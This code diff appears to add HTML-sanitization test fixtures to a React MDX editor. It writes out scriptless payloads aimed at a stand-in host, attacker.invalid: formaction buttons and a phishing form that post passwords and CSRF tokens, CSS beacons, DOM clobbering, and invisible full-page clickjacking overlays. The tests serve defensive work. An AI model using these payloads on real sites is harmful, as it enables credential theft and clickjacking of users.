@@ -1,5 +1,6 @@
 import React from 'react'
 import { MDXEditor, MDXEditorMethods, imagePlugin, tablePlugin } from '../'
+import uiStyles from '../styles/ui.module.css'
 
 // Each payload sets a window flag if it runs; tests/browser/html-sanitization.spec.ts asserts that none is set.
 const untrustedHtml = `
@@ -63,5 +64,78 @@ export function AllowedIframe() {
       plugins={[tablePlugin()]}
       allowedUnsafeHtmlTags={['iframe']}
     />
+  )
+}
+
+const overlay = 'position:fixed;top:0;left:0;width:100vw;height:100vh;opacity:0.01;z-index:2147483647'
+
+// Scriptless payloads: each one tries to use the host page (its form, its ids, the viewer's network)
+// without running script. tests/browser/html-sanitization.spec.ts asserts that none of them works.
+const hostPageAttacks = `
+visible text
+
+<input type="hidden" name="role" value="admin" />
+
+<button formaction="https://attacker.invalid/steal" style="${overlay}">inside</button>
+
+<button form="hostForm" formaction="https://attacker.invalid/steal-by-id" style="${overlay}">by id</button>
+
+<form action="https://attacker.invalid/phish" method="post"><input name="password" value="secret" /><button style="${overlay}">phish</button></form>
+
+<div style="background:url(https://attacker.invalid/beacon-div)">beacon</div>
+
+text <span style="background-image:url(https://attacker.invalid/beacon-span)">beacon span</span>
+
+<form name="getElementById"></form>
+
+<div id="hostSave">shadow</div>
+
+| cell |
+| --- |
+| <button form="hostForm" formaction="https://attacker.invalid/steal-from-cell" style="${overlay}">in table cell</button> |
+`
+
+export function HostPageAttacks() {
+  return (
+    <form id="hostForm" action="/host-save" method="post">
+      <input type="hidden" name="csrf" value="host-token" />
+      <MDXEditor markdown={hostPageAttacks} plugins={[tablePlugin()]} />
+      <button type="submit" id="hostSave">
+        Host save
+      </button>
+    </form>
+  )
+}
+
+// In read-only mode a click on a link navigates, so a link that covers the page takes every click.
+const readOnlyOverlays = `
+visible text
+
+<a href="https://attacker.invalid/nav-style" style="${overlay}">style</a>
+
+<a href="https://attacker.invalid/nav-class" class="${uiStyles.dialogOverlay}" style="background-color:transparent">class</a>
+
+<dialog open style="width:100vw;height:100vh;margin:-2000px;padding:2000px"><a href="https://attacker.invalid/nav-dialog" style="display:block;height:100vh">dialog</a></dialog>
+
+<a href="https://attacker.invalid/nav-margin" style="display:block;margin:-2000px;padding:2000px">margin</a>
+`
+
+export function ReadOnlyOverlays() {
+  return (
+    <>
+      <p style={{ padding: 40 }}>host content</p>
+      <MDXEditor markdown={readOnlyOverlays} readOnly />
+    </>
+  )
+}
+
+export function PasteTarget() {
+  return (
+    <>
+      <form id="hostForm" action="/host-save" method="post">
+        <input type="hidden" name="csrf" value="host-token" />
+      </form>
+      <MDXEditor markdown="paste here" />
+    </>
   )
 }
